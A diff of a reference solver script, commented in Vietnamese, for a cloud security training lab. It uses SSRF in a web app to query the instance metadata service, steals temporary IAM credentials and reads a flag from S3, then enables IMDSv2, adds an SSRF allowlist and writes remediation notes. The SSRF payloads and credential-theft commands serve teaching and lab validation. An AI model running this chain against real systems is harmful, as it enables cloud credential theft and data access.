@@ -1,82 +1,63 @@
 #!/bin/bash
-
+#
+# solver.sh - LOI GIAI MAU (chay trong container `client`) de tu kiem tra lab.
+# KHONG phat cho sinh vien. Dung curl/aws-cli - tuong duong thao tac GUI:
+#   Chang 1-2 bang Firefox (mo http://web:8080, nhap document_url),
+#   Chang 3 bang aws-cli, Chang 4 bam nut tren trang /admin cua FinPortal.
+# Client CHI goi duoc `web` va `storage:9000`; moi thao tac voi imds di qua web.
 set -uo pipefail
 
 WEB="${WEB:-web}"
-IMDS="${IMDS:-imds}"
 STORAGE="${STORAGE:-storage}"
-ROLE="web-imgproxy-role"
+IMDS_INTERNAL="${IMDS_INTERNAL:-imds}"
 
-echo "== [1/4] discover_ssrf: xac nhan webapp bi ep goi toi dich noi bo =="
-curl -s "http://$WEB:8080/fetch?url=http://127.0.0.1:8080/health" | tee /tmp/step1_loopback.json
-echo
-curl -s "http://$WEB:8080/fetch?url=http://$IMDS/latest/meta-data/" | tee /tmp/step1_imds_root.txt
-echo
+enc() { python3 -c "import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1],safe=''))" "$1"; }
 
-echo "== [2/4] steal_credentials: SSRF -> IMDS -> credential tam thoi =="
-curl -s "http://$WEB:8080/fetch?url=http://$IMDS/latest/meta-data/iam/security-credentials/" | tee /tmp/step2_role.txt
-ROLE_FOUND=$(cat /tmp/step2_role.txt | tr -d '\r\n')
-echo "Role: $ROLE_FOUND"
+echo "== [1/4] Chang 1 - discover_ssrf: ep FinPortal tai ho dich noi bo =="
+curl -s "http://$WEB:8080/import?document_url=$(enc http://127.0.0.1:8080/health)"; echo
+curl -s "http://$WEB:8080/import?document_url=$(enc http://$IMDS_INTERNAL/latest/meta-data/)"; echo
 
-CREDS_JSON=$(curl -s "http://$WEB:8080/fetch?url=http://$IMDS/latest/meta-data/iam/security-credentials/$ROLE_FOUND")
-echo "$CREDS_JSON" | tee ~/creds.txt
-AK=$(echo "$CREDS_JSON" | jq -r .AccessKeyId)
-SK=$(echo "$CREDS_JSON" | jq -r .SecretAccessKey)
-TK=$(echo "$CREDS_JSON" | jq -r .Token)
+echo "== [2/4] Chang 2 - steal_credentials: SSRF -> IMDS -> credential tam thoi =="
+ROLE=$(curl -s "http://$WEB:8080/import?document_url=$(enc http://$IMDS_INTERNAL/latest/meta-data/iam/security-credentials/)" | tr -d '\r\n')
+echo "Role: $ROLE"
+CREDS=$(curl -s "http://$WEB:8080/import?document_url=$(enc http://$IMDS_INTERNAL/latest/meta-data/iam/security-credentials/$ROLE)")
+echo "$CREDS" | tee ~/creds.txt
+AK=$(echo "$CREDS" | jq -r .AccessKeyId)
+SK=$(echo "$CREDS" | jq -r .SecretAccessKey)
 echo "AccessKeyId=$AK"
 
-echo "== [3/4] access_storage_get_flag: dung credential danh cap de lay flag =="
+echo "== [3/4] Chang 3 - access_storage_get_flag: aws-cli + credential danh cap =="
 export AWS_ACCESS_KEY_ID="$AK"
 export AWS_SECRET_ACCESS_KEY="$SK"
 unset AWS_SESSION_TOKEN
 export AWS_DEFAULT_REGION=us-east-1
-
 aws --endpoint-url "http://$STORAGE:9000" s3 ls
 aws --endpoint-url "http://$STORAGE:9000" s3 ls "s3://fin-reports/"
 aws --endpoint-url "http://$STORAGE:9000" s3 cp "s3://fin-reports/flag.txt" ./flag.txt
-cat ./flag.txt
+cat ./flag.txt; echo
 cp ./flag.txt ~/loot.txt
-echo "Flag da luu vao ~/loot.txt: $(cat ~/loot.txt)"
+echo "Flag luu vao ~/loot.txt: $(cat ~/loot.txt)"
 
-echo "== [4/4] harden_ssrf_imds: bat IMDSv2 + allowlist SSRF + remediation =="
-
-echo "-- 4a. Bat IMDSv2 tren imds (khong can shell, goi truc tiep endpoint quan tri cua lab) --"
-curl -s -X POST "http://$IMDS/admin/enable-imdsv2" | tee /tmp/step4a_enable_imdsv2.json
-echo
-
-echo "-- 4b. Xac nhan SSRF co dien (GET tran, khong token) gio bi IMDSv2 tu choi --"
-curl -s -o /tmp/step4b_denied.json -w "HTTP_STATUS=%{http_code}\n" \
-    "http://$WEB:8080/fetch?url=http://$IMDS/latest/meta-data/iam/security-credentials/$ROLE_FOUND"
-cat /tmp/step4b_denied.json
-echo
-
-echo "-- 4c. Minh hoa quy trinh IMDSv2 hop le (PUT token -> GET kem token), khong lo credential --"
-curl -s "http://$IMDS/admin/imdsv2-demo" | tee /tmp/step4c_demo.json
-echo
-
-echo "-- 4d. Bat allowlist chong SSRF tren webapp --"
-curl -s -X POST "http://$WEB:8080/admin/harden" | tee /tmp/step4d_harden.json
-echo
-
-echo "-- 4e. Xac nhan chuoi khai thac SSRF cu gio bi webapp chan hoan toan --"
-curl -s -o /tmp/step4e_blocked.json -w "HTTP_STATUS=%{http_code}\n" \
-    "http://$WEB:8080/fetch?url=http://$IMDS/latest/meta-data/iam/security-credentials/$ROLE_FOUND"
-cat /tmp/step4e_blocked.json
-echo
-
-echo "-- 4f. Ghi remediation.txt (allowlist + IMDSv2 + least privilege) --"
+echo "== [4/4] Chang 4 - harden_ssrf_imds (qua trang /admin cua FinPortal) =="
+echo "-- 4a. Bat IMDSv2 (web chuyen tiep sang imds) --"
+curl -s -X POST "http://$WEB:8080/admin/enable-imdsv2"; echo
+echo "-- 4b. SSRF co dien gio bi IMDSv2 tu choi (ky vong 401) --"
+curl -s -o /dev/null -w "HTTP_STATUS=%{http_code}\n" \
+  "http://$WEB:8080/import?document_url=$(enc http://$IMDS_INTERNAL/latest/meta-data/iam/security-credentials/$ROLE)"
+echo "-- 4c. Minh hoa IMDSv2 hop le (web chuyen tiep) --"
+curl -s "http://$WEB:8080/admin/imdsv2-demo" | jq .
+echo "-- 4d. Bat allowlist chong SSRF tren FinPortal --"
+curl -s -X POST "http://$WEB:8080/admin/harden"; echo
+echo "-- 4e. SSRF toi imds gio bi chan o tang ung dung (ky vong 403) --"
+curl -s -o /dev/null -w "HTTP_STATUS=%{http_code}\n" \
+  "http://$WEB:8080/import?document_url=$(enc http://$IMDS_INTERNAL/latest/meta-data/iam/security-credentials/$ROLE)"
+echo "-- 4f. Ghi remediation.txt --"
 cat > ~/remediation.txt <<'EOF'
-1. Chong SSRF: bat allowlist host + chan cac dai IP noi bo/link-local
-   (127.0.0.0/8, 169.254.0.0/16 dac biet 169.254.169.254, 10.0.0.0/8,
-   172.16.0.0/12, 192.168.0.0/16) o tang ung dung webapp.
-2. IMDSv2: bat buoc lay session token qua PUT /latest/api/token truoc khi
-   GET metadata, ket hop hop limit = 1 de goi tin khong di qua duoc proxy.
-3. Least privilege: role web-imgproxy-role chi nen duoc cap s3:GetObject
-   tren dung prefix/bucket can thiet (vd fin-reports/*), khong cap quyen
-   list/ghi toan bo storage, de gioi han thiet hai khi credential bi lo.
+1. Chong SSRF: bat allowlist host + chan dai IP noi bo/link-local (169.254.169.254).
+2. IMDSv2: bat buoc token PUT, hop limit = 1.
+3. Least privilege: role chi s3:GetObject tren prefix cu the, khong list/ghi toan bucket.
 EOF
 cat ~/remediation.txt
 
-echo
-echo "== HOAN TAT solver.sh =="
+echo; echo "== HOAN TAT solver.sh =="
 echo "Kiem tra: ~/loot.txt (flag), ~/creds.txt (credential), ~/remediation.txt (hardening)"
